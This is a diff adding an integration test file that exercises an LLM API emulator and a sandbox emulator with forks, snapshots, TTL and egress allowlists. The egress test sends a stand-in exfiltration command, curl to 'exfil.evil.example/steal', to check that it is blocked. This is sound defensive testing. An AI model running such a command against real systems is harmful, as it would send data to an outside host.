@@ -1,0 +1,418 @@
+// spec/models/index.md, "Story: Record every model call"; spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Clean up after me"
+import { assert, it } from "@effect/vitest"
+import { NAMESPACE_HEADER, Twins, startTwins } from "../src/index.ts"
+import { llmTwinKeys } from "../src/llm.vibe"
+
+module node {
+  import { createEmulatorControlClient, parseSseStream as rawParseSseStream } from "vibestack/emulate"
+
+  export { createEmulatorControlClient }
+
+  /** @throws {never} */
+  export function parseSseEvents(text: string): ReadonlyArray<string | undefined> {
+    return rawParseSseStream(text).map((e) => e.event)
+  }
+
+  export interface Answered {
+    readonly status: number
+    readonly headers: Readonly<Record<string, string>>
+    readonly text: string
+    readonly json: any
+  }
+
+  /** @throws {never} */
+  export function jsonOf(text: string): any {
+    try {
+      return JSON.parse(text)
+    } catch {
+      return undefined
+    }
+  }
+
+  export async function http(
+    method: string,
+    url: string,
+    options: { readonly body?: unknown; readonly headers?: Readonly<Record<string, string>> } = {},
+  ): Promise<Answered> {
+    const body = options.body === undefined ? undefined : JSON.stringify(options.body)
+    const headers = { ...(options.body === undefined ? {} : { "content-type": "application/json" }), ...options.headers }
+    const response = await fetch(url, { method, headers, body: method === "GET" || method === "HEAD" ? undefined : body })
+    const text = await response.text()
+    return { status: response.status, headers: Object.fromEntries(response.headers.entries()), text, json: jsonOf(text) }
+  }
+
+  /** @throws {never} */
+  export function alive(pid: number): boolean {
+    try {
+      process.kill(pid, 0)
+      return true
+    } catch {
+      return false
+    }
+  }
+}
+
+import { alive, createEmulatorControlClient, http, parseSseEvents } from node
+
+effect function same(actual: unknown, expected: unknown) {
+  try Effect.try(() => assert.deepStrictEqual(actual, expected))
+}
+
+effect function waitFor<A>(probe: () => A!unknown, done: (value: A) => boolean) {
+  for (let attempt = 0; attempt < 200; attempt += 1) {
+    const value = try probe()
+    if (done(value)) return value
+    try sleep("20 millis")
+  }
+  return try probe()
+}
+
+it.live(`LLM emulator serves Anthropic, OpenAI/xAI/Meta, and Gemini JSON+SSE+tool_use with deterministic token metering, strict scripting, namespace isolation, and FaultArmory (spec/models/index.md, "Story: Record every model call")`, () => effect {
+  provide startTwins(["llm", "clock"]) {
+    const { endpoints } = try Twins
+    const llm = endpoints.llm
+    const origin = llm.replace(/\/llm$/, "")
+    const nsA = { [NAMESPACE_HEADER]: "ns-llm-a" }
+    const nsB = { [NAMESPACE_HEADER]: "ns-llm-b" }
+    const antHeaders = { "x-api-key": llmTwinKeys.anthropic, "anthropic-version": "2023-06-01", ...nsA }
+    const oaiHeaders = { authorization: `Bearer ${llmTwinKeys.openai}`, ...nsA }
+    const gemHeaders = { "x-goog-api-key": llmTwinKeys.gemini, ...nsA }
+
+    const antNoKey = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, { headers: { "anthropic-version": "2023-06-01", ...nsA }, body: { model: "claude-sonnet-4-6", max_tokens: 64, messages: [{ role: "user", content: "hi" }] } }))
+    const antNoVersion = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, { headers: { "x-api-key": llmTwinKeys.anthropic, ...nsA }, body: { model: "claude-sonnet-4-6", max_tokens: 64, messages: [{ role: "user", content: "hi" }] } }))
+    const antModels = try promise(() => http("GET", `${llm}/anthropic/v1/models`, { headers: antHeaders }))
+    const antCount = try promise(() => http("POST", `${llm}/anthropic/v1/messages/count_tokens`, { headers: antHeaders, body: { model: "claude-sonnet-4-6", messages: [{ role: "user", content: "Count these words carefully" }] } }))
+    const antJson = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: antHeaders,
+      body: { model: "claude-sonnet-4-6", max_tokens: 128, system: [{ type: "text", text: "You are helpful.", cache_control: { type: "ephemeral" } }], messages: [{ role: "user", content: "Hello Claude" }] },
+    }))
+    try same(
+      {
+        auth: [antNoKey.status, antNoKey.json.error.type, antNoVersion.status, antNoVersion.json.error.type],
+        models: [antModels.status, antModels.json.data.length >= 3],
+        count: [antCount.status, antCount.json.input_tokens > 0],
+        json: [antJson.status, antJson.json.type, antJson.json.content[0].text, antJson.json.usage.input_tokens > 0, antJson.json.usage.output_tokens > 0, antJson.json.usage.cache_read_input_tokens > 0],
+      },
+      {
+        auth: [401, "authentication_error", 400, "invalid_request_error"],
+        models: [200, true],
+        count: [200, true],
+        json: [200, "message", "Echo: Hello Claude", true, true, true],
+      },
+    )
+
+    try promise(() => http("POST", `${origin}/__control/llm/script`, {
+      headers: nsA,
+      body: {
+        replies: [
+          { kind: "tool_use", id: "toolu_weather_1", name: "get_weather", input: { city: "Paris" }, text: "Checking weather.", usage: { inputTokens: 120, outputTokens: 45, cachedTokens: 60 } },
+          { kind: "tool_use", id: "toolu_weather_2", name: "get_weather", input: { city: "Tokyo" }, usage: { inputTokens: 80, outputTokens: 30, cachedTokens: 20 } },
+          { kind: "error", status: 529, errorType: "overloaded_error", message: "Anthropic overloaded", retryAfter: 7 },
+        ],
+      },
+    }))
+    const antToolJson = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: antHeaders,
+      body: { model: "claude-sonnet-4-6", max_tokens: 256, tools: [{ name: "get_weather", input_schema: { type: "object" } }], messages: [{ role: "user", content: "Weather in Paris?" }] },
+    }))
+    const antToolStream = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: antHeaders,
+      body: { model: "claude-sonnet-4-6", max_tokens: 256, stream: true, messages: [{ role: "user", content: "Weather in Tokyo?" }] },
+    }))
+    const antOverload = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: antHeaders,
+      body: { model: "claude-sonnet-4-6", max_tokens: 64, messages: [{ role: "user", content: "Retry me" }] },
+    }))
+    const antEvents = parseSseEvents(antToolStream.text)
+    try same(
+      {
+        toolJson: [antToolJson.status, antToolJson.json.stop_reason, antToolJson.json.content[1].type, antToolJson.json.content[1].name, antToolJson.json.usage.input_tokens, antToolJson.json.usage.output_tokens, antToolJson.json.usage.cache_read_input_tokens],
+        toolStream: [antToolStream.status, antToolStream.headers["content-type"].includes("text/event-stream"), antEvents[0], antEvents.includes("content_block_delta"), antEvents[antEvents.length - 1], antToolStream.text.includes("input_json_delta"), antToolStream.text.includes("Tokyo")],
+        overload: [antOverload.status, antOverload.json.error.type, antOverload.headers["retry-after"]],
+      },
+      {
+        toolJson: [200, "tool_use", "tool_use", "get_weather", 120, 45, 60],
+        toolStream: [200, true, "message_start", true, "message_stop", true, true],
+        overload: [529, "overloaded_error", "7"],
+      },
+    )
+
+    const oaiModels = try promise(() => http("GET", `${llm}/openai/v1/models`, { headers: oaiHeaders }))
+    const oaiNoStore = try promise(() => http("POST", `${llm}/openai/v1/responses`, {
+      headers: oaiHeaders,
+      body: { model: "gpt-6.2-sol", store: false, input: "Plan the migration" },
+    }))
+    const oaiNoStoreLookup = try promise(() => http("GET", `${llm}/openai/v1/responses/${String(oaiNoStore.json.id)}`, { headers: oaiHeaders }))
+    const oaiStored = try promise(() => http("POST", `${llm}/openai/v1/responses`, {
+      headers: oaiHeaders,
+      body: { model: "gpt-6.2-sol", store: true, input: "Remember this" },
+    }))
+    const oaiStoredLookup = try promise(() => http("GET", `${llm}/openai/v1/responses/${String(oaiStored.json.id)}`, { headers: oaiHeaders }))
+    const oaiStream = try promise(() => http("POST", `${llm}/openai/v1/responses`, {
+      headers: oaiHeaders,
+      body: { model: "gpt-6.2-sol", store: false, stream: true, input: "Stream response" },
+    }))
+    const siwcLimited = try promise(() => http("POST", `${llm}/openai/v1/responses`, {
+      headers: { authorization: `Bearer ${llmTwinKeys.siwcLimited}`, ...nsA },
+      body: { model: "gpt-6.2-sol", store: false, input: "Should hit SIWC cap" },
+    }))
+    const oaiChat = try promise(() => http("POST", `${llm}/openai/v1/chat/completions`, {
+      headers: oaiHeaders,
+      body: { model: "gpt-6.2-sol", messages: [{ role: "user", content: "Chat test" }] },
+    }))
+    const xaiChat = try promise(() => http("POST", `${llm}/xai/v1/chat/completions`, {
+      headers: { authorization: `Bearer ${llmTwinKeys.xai}`, ...nsA },
+      body: { model: "grok-4.7", messages: [{ role: "user", content: "Hello Grok" }] },
+    }))
+    const metaChat = try promise(() => http("POST", `${llm}/meta/v1/chat/completions`, {
+      headers: { authorization: `Bearer ${llmTwinKeys.meta}`, ...nsA },
+      body: { model: "muse-spark-1.3", stream: true, messages: [{ role: "user", content: "Hello Muse" }] },
+    }))
+    try same(
+      {
+        models: [oaiModels.status, oaiModels.json.object, (oaiModels.json.data as ReadonlyArray<{ readonly id: string }>).some((m) => m.id === "gpt-6.2-sol")],
+        noStore: [oaiNoStore.status, oaiNoStore.json.store, oaiNoStore.json.output_text, oaiNoStoreLookup.status],
+        stored: [oaiStored.status, oaiStoredLookup.status, oaiStoredLookup.json.id === oaiStored.json.id],
+        stream: [oaiStream.status, oaiStream.text.includes("response.created"), oaiStream.text.includes("response.completed"), oaiStream.text.includes("[DONE]")],
+        siwc: [siwcLimited.status, siwcLimited.json.error.code],
+        chat: [oaiChat.status, oaiChat.json.choices[0].message.content, oaiChat.json.usage.prompt_tokens > 0, oaiChat.json.usage.completion_tokens > 0],
+        aliases: [xaiChat.status, xaiChat.json.model, xaiChat.json.choices[0].message.content, metaChat.status, metaChat.headers["content-type"].includes("text/event-stream"), metaChat.text.includes("[DONE]")],
+      },
+      {
+        models: [200, "list", true],
+        noStore: [200, false, "Echo: Plan the migration", 404],
+        stored: [200, 200, true],
+        stream: [200, true, true, true],
+        siwc: [429, "subscription_sharing_usage_limit_exceeded"],
+        chat: [200, "Echo: Chat test", true, true],
+        aliases: [200, "grok-4.7", "Echo: Hello Grok", 200, true, true],
+      },
+    )
+
+    const gemBadAuth = try promise(() => http("POST", `${llm}/gemini/v1beta/models/gemini-4-hydrogen:generateContent`, { headers: nsA, body: { contents: [{ role: "user", parts: [{ text: "hi" }] }] } }))
+    const gemJson = try promise(() => http("POST", `${llm}/gemini/v1beta/models/gemini-4-hydrogen:generateContent`, {
+      headers: gemHeaders,
+      body: { contents: [{ role: "user", parts: [{ text: "Explain VibeCloud" }] }] },
+    }))
+    const gemStream = try promise(() => http("POST", `${llm}/gemini/v1beta/models/gemini-4-hydrogen:streamGenerateContent?alt=sse`, {
+      headers: gemHeaders,
+      body: { contents: [{ role: "user", parts: [{ text: "Stream Gemini" }] }] },
+    }))
+    try same(
+      {
+        badAuth: [gemBadAuth.status, gemBadAuth.json.error.status],
+        json: [gemJson.status, gemJson.json.candidates[0].content.parts[0].text, gemJson.json.usageMetadata.promptTokenCount > 0, gemJson.json.usageMetadata.candidatesTokenCount > 0],
+        stream: [gemStream.status, gemStream.headers["content-type"].includes("text/event-stream"), gemStream.text.includes("Stream Gemini"), gemStream.text.includes("usageMetadata")],
+      },
+      {
+        badAuth: [401, "UNAUTHENTICATED"],
+        json: [200, "Echo: Explain VibeCloud", true, true],
+        stream: [200, true, true, true],
+      },
+    )
+
+    try promise(() => http("POST", `${origin}/__control/llm/script`, {
+      headers: nsA,
+      body: {
+        reset: true,
+        strict: true,
+        rules: [
+          {
+            id: "billing-rule",
+            textContains: "calculate invoice",
+            respond: { kind: "text", text: "Invoice total: $12.00", usage: { inputTokens: 500, outputTokens: 100, cachedTokens: 250 } },
+          },
+        ],
+      },
+    }))
+    const matched = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: antHeaders,
+      body: { model: "claude-sonnet-4-6", max_tokens: 64, messages: [{ role: "user", content: "Please calculate invoice now" }] },
+    }))
+    const unmatched = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: antHeaders,
+      body: { model: "claude-sonnet-4-6", max_tokens: 64, messages: [{ role: "user", content: "Totally unscripted prompt" }] },
+    }))
+    const nsBUnrestricted = try promise(() => http("POST", `${llm}/anthropic/v1/messages`, {
+      headers: { "x-api-key": llmTwinKeys.anthropic, "anthropic-version": "2023-06-01", ...nsB },
+      body: { model: "claude-sonnet-4-6", max_tokens: 64, messages: [{ role: "user", content: "Ns B stays independent" }] },
+    }))
+    const usageA = try promise(() => http("GET", `${origin}/__control/llm/usage`, { headers: nsA }))
+    const usageB = try promise(() => http("GET", `${origin}/__control/llm/usage`, { headers: nsB }))
+    const ctrlA = try Effect.try(() => createEmulatorControlClient(origin, "ns-llm-a"))
+    try promise(() => ctrlA.armFault({ method: "POST", path: "/llm/openai/v1/chat/completions", status: 429, retryAfter: 15, remaining: 1 }))
+    const faultedA = try promise(() => http("POST", `${llm}/openai/v1/chat/completions`, { headers: oaiHeaders, body: { model: "gpt-6.2-sol", messages: [{ role: "user", content: "rate limited" }] } }))
+    const unaffectedB = try promise(() => http("POST", `${llm}/openai/v1/chat/completions`, { headers: { authorization: `Bearer ${llmTwinKeys.openai}`, ...nsB }, body: { model: "gpt-6.2-sol", messages: [{ role: "user", content: "ns b ok" }] } }))
+    try same(
+      {
+        matched: [matched.status, matched.json.content[0].text, matched.json.usage.input_tokens, matched.json.usage.output_tokens, matched.json.usage.cache_read_input_tokens],
+        unmatched: [unmatched.status, unmatched.json.error.code],
+        nsB: [nsBUnrestricted.status, nsBUnrestricted.json.content[0].text],
+        usage: [usageA.json.totals.requests > usageB.json.totals.requests, usageB.json.totals.requests, usageA.json.byVendor.anthropic.inputTokens >= 700],
+        fault: [faultedA.status, faultedA.headers["retry-after"], unaffectedB.status],
+      },
+      {
+        matched: [200, "Invoice total: $12.00", 500, 100, 250],
+        unmatched: [500, "unmatched_canned_request"],
+        nsB: [200, "Echo: Ns B stays independent"],
+        usage: [true, 1, true],
+        fault: [429, "15", 200],
+      },
+    )
+  }
+})
+
+it.live(`Boat emulator isolates namespaces and subprocesses, forks with idempotency and start caps, extends TTL, manages saved snapshots, and enforces egress allowlists and noEnv (spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Clean up after me")`, () => effect {
+  provide startTwins(["boat", "clock"]) {
+    const { endpoints } = try Twins
+    const boat = endpoints.boat
+    const origin = boat.replace(/\/boat$/, "")
+    const auth = { authorization: "Bearer boat_em_compute" }
+    const nsA = { ...auth, [NAMESPACE_HEADER]: "ns-boat-a" }
+    const nsB = { ...auth, [NAMESPACE_HEADER]: "ns-boat-b" }
+    const ctrlA = try Effect.try(() => createEmulatorControlClient(origin, "ns-boat-a"))
+    const ctrlB = try Effect.try(() => createEmulatorControlClient(origin, "ns-boat-b"))
+
+    const createdA = try promise(() => http("POST", `${boat}/sandboxes`, { headers: nsA, body: { name: "alpha-box", ttlSeconds: 300 } }))
+    const idA: string = createdA.json.sandbox.id
+    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${idA}`, { headers: nsA })), (r) => r.json.sandbox.state === "ready")
+
+    const createdB = try promise(() => http("POST", `${boat}/sandboxes`, { headers: nsB, body: { name: "beta-box", ttlSeconds: 300 } }))
+    const idB: string = createdB.json.sandbox.id
+    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${idB}`, { headers: nsB })), (r) => r.json.sandbox.state === "ready")
+
+    const bgA = try promise(() => http("POST", `${boat}/sandboxes/${idA}/commands`, { headers: nsA, body: { command: "sleep 60", detached: true } }))
+    const bgB = try promise(() => http("POST", `${boat}/sandboxes/${idB}/commands`, { headers: nsB, body: { command: "sleep 60", detached: true } }))
+    const pidA = Number(bgA.json.pid)
+    const pidB = Number(bgB.json.pid)
+    const bCannotSeeA = try promise(() => http("GET", `${boat}/sandboxes/${idA}`, { headers: nsB }))
+    try promise(() => ctrlB.reset())
+    try promise(() => http("GET", `${boat}/sandboxes`, { headers: nsB }))
+    const bDeadAfterReset = try waitFor(() => succeed(alive(pidB)), (isUp) => !isUp)
+    const aStillAlive = alive(pidA)
+    try same(
+      { crossNs: bCannotSeeA.status, bDead: bDeadAfterReset, aAlive: aStillAlive },
+      { crossNs: 404, bDead: false, aAlive: true },
+    )
+
+    try promise(() => http("POST", `${boat}/sandboxes/${idA}/commands`, { headers: nsA, body: { command: "printf 'parent-state' > marker.txt" } }))
+    const forked1 = try promise(() => http("POST", `${boat}/sandboxes/${idA}/fork`, { headers: { ...nsA, "idempotency-key": "fork-1" }, body: { name: "alpha-fork" } }))
+    const forkedReplay = try promise(() => http("POST", `${boat}/sandboxes/${idA}/fork`, { headers: { ...nsA, "idempotency-key": "fork-1" }, body: { name: "alpha-fork" } }))
+    const forkedConflict = try promise(() => http("POST", `${boat}/sandboxes/${idA}/fork`, { headers: { ...nsA, "idempotency-key": "fork-1" }, body: { name: "different-fork" } }))
+    const forkId: string = forked1.json.sandbox.id
+    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${forkId}`, { headers: nsA })), (r) => r.json.sandbox.state === "ready")
+    const forkRead = try promise(() => http("POST", `${boat}/sandboxes/${forkId}/commands`, { headers: nsA, body: { command: "cat marker.txt && printf 'fork-edit' > marker.txt" } }))
+    const parentRead = try promise(() => http("POST", `${boat}/sandboxes/${idA}/commands`, { headers: nsA, body: { command: "cat marker.txt" } }))
+    try promise(() => http("POST", `${origin}/__control/boat/script`, { headers: nsA, body: { startsPerDay: 2 } }))
+    const forkCapped = try promise(() => http("POST", `${boat}/sandboxes/${idA}/fork`, { headers: nsA, body: { name: "over-cap-fork" } }))
+    try same(
+      {
+        fork: [forked1.status, forked1.json.forkedFrom === idA, forkedReplay.json.sandbox.id === forkId, forkedConflict.status, forkedConflict.json.code],
+        cow: [forkRead.json.stdout, parentRead.json.stdout],
+        cap: [forkCapped.status, forkCapped.json.code],
+      },
+      {
+        fork: [202, true, true, 409, "idempotency_key_reused"],
+        cow: ["parent-state", "parent-state"],
+        cap: [429, "rate_limited"],
+      },
+    )
+
+    try promise(() => http("POST", `${origin}/__control/clock`, { headers: nsA, body: { advance: 200_000 } }))
+    const extended = try promise(() => http("POST", `${boat}/sandboxes/${idA}/extend`, { headers: nsA, body: { ttlSeconds: 600 } }))
+    const badExtend = try promise(() => http("POST", `${boat}/sandboxes/${idA}/extend`, { headers: nsA, body: { ttlSeconds: -5 } }))
+    try promise(() => http("POST", `${origin}/__control/clock`, { headers: nsA, body: { advance: 200_000 } }))
+    const stillReady = try promise(() => http("GET", `${boat}/sandboxes/${idA}`, { headers: nsA }))
+    try promise(() => http("POST", `${origin}/__control/clock`, { headers: nsA, body: { advance: 500_000 } }))
+    const expiredAfterExtend = try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${idA}`, { headers: nsA })), (r) => r.json.sandbox.state === "archived")
+    const extendArchived = try promise(() => http("POST", `${boat}/sandboxes/${idA}/extend`, { headers: nsA, body: { ttlSeconds: 300 } }))
+    try same(
+      {
+        extended: [extended.status, extended.json.type, extended.json.ttlSeconds],
+        badExtend: badExtend.status,
+        stillReady: stillReady.json.sandbox.state,
+        expired: expiredAfterExtend.json.sandbox.state,
+        extendArchived: [extendArchived.status, extendArchived.json.code],
+      },
+      {
+        extended: [200, "sandbox.extended", 600],
+        badExtend: 400,
+        stillReady: "ready",
+        expired: "archived",
+        extendArchived: [409, "sandbox_not_running"],
+      },
+    )
+
+    const snapOld = try promise(() => http("POST", `${boat}/saved-snapshots`, { headers: nsA, body: { sandboxId: forkId, name: "tpl-old" } }))
+    try promise(() => http("POST", `${origin}/__control/clock`, { headers: nsA, body: { advance: 15 * 24 * 60 * 60 * 1000 } }))
+    const snapNew = try promise(() => http("POST", `${boat}/saved-snapshots`, { headers: nsA, body: { sandboxId: forkId, name: "tpl-new" } }))
+    const allSnaps = try promise(() => http("GET", `${boat}/saved-snapshots`, { headers: nsA }))
+    const staleSnaps = try promise(() => http("GET", `${boat}/saved-snapshots?olderThanDays=14`, { headers: nsA }))
+    const oneSnap = try promise(() => http("GET", `${boat}/saved-snapshots/tpl-old`, { headers: nsA }))
+    const delSnap = try promise(() => http("DELETE", `${boat}/saved-snapshots/tpl-old`, { headers: nsA }))
+    const goneSnap = try promise(() => http("GET", `${boat}/saved-snapshots/tpl-old`, { headers: nsA }))
+    try same(
+      {
+        created: [snapOld.status, snapNew.status],
+        listed: [allSnaps.status, allSnaps.json.count],
+        stale: [staleSnaps.json.count, staleSnaps.json.snapshots[0].name, staleSnaps.json.snapshots[0].ageDays >= 14, staleSnaps.json.snapshots[0].dailyCostDollars],
+        one: [oneSnap.status, oneSnap.json.snapshot.name],
+        deleted: [delSnap.status, delSnap.json.deleted, goneSnap.status],
+      },
+      {
+        created: [202, 202],
+        listed: [200, 2],
+        stale: [1, "tpl-old", true, 0.056],
+        one: [200, "tpl-old"],
+        deleted: [200, true, 404],
+      },
+    )
+
+    try promise(() => http("POST", `${origin}/__control/boat/script`, { headers: nsB, body: { startsPerDay: 20, accountEnv: { ACCOUNT_SECRET: "top-secret-token" } } }))
+    const normalBox = try promise(() => http("POST", `${boat}/sandboxes`, { headers: nsB, body: { name: "normal-box", env: { USER_VAR: "ok" } } }))
+    const normalId: string = normalBox.json.sandbox.id
+    const allowlistedBox = try promise(() => http("POST", `${boat}/sandboxes`, {
+      headers: nsB,
+      body: {
+        name: "allowlisted-box",
+        noEnv: true,
+        env: { IGNORED_VAR: "nope" },
+        network: { mode: "allowlist", allow: ["registry.npmjs.org", "*.github.com"] },
+      },
+    }))
+    const allowlistedId: string = allowlistedBox.json.sandbox.id
+    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${normalId}`, { headers: nsB })), (r) => r.json.sandbox.state === "ready")
+    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${allowlistedId}`, { headers: nsB })), (r) => r.json.sandbox.state === "ready")
+
+    const normalSecret = try promise(() => http("POST", `${boat}/sandboxes/${normalId}/commands`, { headers: nsB, body: { command: "printf '%s:%s' \"${ACCOUNT_SECRET:-unset}\" \"${USER_VAR:-unset}\"" } }))
+    const allowlistedSecret = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/commands`, { headers: nsB, body: { command: "printf '%s:%s:%s' \"${ACCOUNT_SECRET:-unset}\" \"${IGNORED_VAR:-unset}\" \"${BOAT_NO_ENV:-0}\"" } }))
+    const allowedCheck = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/egress-check`, { headers: nsB, body: { url: "https://api.github.com/repos/acme/app" } }))
+    const blockedCheck = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/egress-check`, { headers: nsB, body: { host: "evil.example" } }))
+    const allowedCmd = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/commands`, { headers: nsB, body: { command: "echo https://registry.npmjs.org/effect" } }))
+    const blockedCmd = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/commands`, { headers: nsB, body: { command: "curl -s https://exfil.evil.example/steal" } }))
+    const egressLogs = try promise(() => http("GET", `${boat}/sandboxes/${allowlistedId}/egress-logs`, { headers: nsB }))
+
+    try promise(() => ctrlA.armFault({ method: "GET", path: "/boat/sandboxes", status: 503, remaining: 1 }))
+    const faultedListA = try promise(() => http("GET", `${boat}/sandboxes`, { headers: nsA }))
+    const okListB = try promise(() => http("GET", `${boat}/sandboxes`, { headers: nsB }))
+    try promise(() => ctrlA.reset())
+    try promise(() => http("GET", `${boat}/sandboxes`, { headers: nsA }))
+    const aDeadAfterReset = try waitFor(() => succeed(alive(pidA)), (isUp) => !isUp)
+    try same(
+      {
+        env: [normalSecret.json.stdout, allowlistedSecret.json.stdout, allowlistedBox.json.sandbox.noEnv, allowlistedBox.json.sandbox.network.mode],
+        egressChecks: [allowedCheck.status, allowedCheck.json.allowed, blockedCheck.status, blockedCheck.json.code, String(blockedCheck.json.reason).includes("evil.example")],
+        egressCmds: [allowedCmd.json.success, blockedCmd.json.success, blockedCmd.json.exitCode, blockedCmd.json.egressBlocked, blockedCmd.json.blockedHost, String(blockedCmd.json.stderr).includes("not in allowlist")],
+        egressLogSummary: [egressLogs.status, (egressLogs.json.logs as ReadonlyArray<{ readonly allowed: boolean }>).length, (egressLogs.json.logs as ReadonlyArray<{ readonly allowed: boolean }>).filter((l) => !l.allowed).length],
+        faultAndCleanup: [faultedListA.status, okListB.status, aDeadAfterReset],
+      },
+      {
+        env: ["top-secret-token:ok", "unset:unset:1", true, "allowlist"],
+        egressChecks: [200, true, 403, "egress_blocked", true],
+        egressCmds: [true, false, 7, true, "exfil.evil.example", true],
+        egressLogSummary: [200, 4, 2],
+        faultAndCleanup: [503, 200, false],
+      },
+    )
+  }
+})
